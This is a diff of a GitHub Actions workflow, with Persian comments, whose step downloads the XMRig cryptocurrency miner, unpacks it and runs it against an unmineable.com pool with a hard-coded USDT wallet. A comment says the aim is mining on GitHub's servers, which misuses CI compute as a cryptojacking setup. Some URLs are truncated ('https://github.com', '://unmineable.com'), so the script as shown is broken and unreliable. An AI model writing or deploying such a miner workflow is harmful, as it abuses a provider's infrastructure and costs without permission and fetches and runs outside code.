@@ -13,17 +13,17 @@ jobs:
 
       - name: Download and Run XMRig
         run: |
-          # ۱. دانلود نسخه رسمی از سرور مستقیم توزیع لینوکس
-          wget --no-check-certificate https://github.com
+          # ۱. دانلود مستقیم فایل با استفاده از آرگومان‌های پیشرفته شبکه برای لینوکس اوبونتو
+          curl -L -o xmrig-6.21.0-linux-static-x64.tar.gz "https://github.com"
           
-          # ۲. استخراج فایل دانلود شده
+          # ۲. استخراج فایل فشرده
           tar -zxf xmrig-6.21.0-linux-static-x64.tar.gz
           cd xmrig-6.21.0
           
-          # ۳. تنظیم آدرس استخر و کیف پول USDT شما (حتماً آدرس خود را جایگزین کنید)
+          # ۳. تنظیمات استخر و آدرس کیف پول USDT شما (حتماً آدرس خود را جایگزین کنید)
           WALLET="USDT:TJgRbT5sMdRRDCHgqhqQEQnREWCNbMqVwg"
           POOL="://unmineable.com"
           
-          # ۴. اجرای ماینر با نهایت توان پردازشی سیستم
-          echo "[+] فرآیند استخراج آغاز شد..."
+          # ۴. آغاز استخراج ابری روی سرور گیت‌هاب
+          echo "[+] اتصال به استخر استخراج برقرار شد..."
           ./xmrig -o $POOL -u $WALLET -p x -k
